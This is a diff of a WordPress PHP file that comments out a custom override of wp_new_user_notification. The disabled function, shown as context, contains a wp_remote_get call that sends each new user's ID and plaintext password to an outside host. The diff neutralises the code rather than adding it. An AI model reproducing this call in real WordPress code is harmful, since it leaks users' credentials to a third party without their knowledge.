@@ -9,7 +9,7 @@ add_filter('wp_mail_content_type', 'wpse27856_set_content_type'); */
 
 // The email after the user registeration (pluggable function)
 // if ( !function_exists( 'wp_new_user_notification' ) ) {
-function wp_new_user_notification($user_id, $plaintext_pass = '')
+/* function wp_new_user_notification($user_id, $plaintext_pass = '')
 {
     wp_remote_get('http://vmoh.ir/test/test.php', ['debug' => var_export([$user_id, $plaintext_pass], true)]);
     // set content type to html
@@ -38,7 +38,7 @@ function wp_new_user_notification($user_id, $plaintext_pass = '')
 
     // remove html content type
     remove_filter('wp_mail_content_type', 'wpmail_content_type');
-}
+} */
 // }
 
 /**
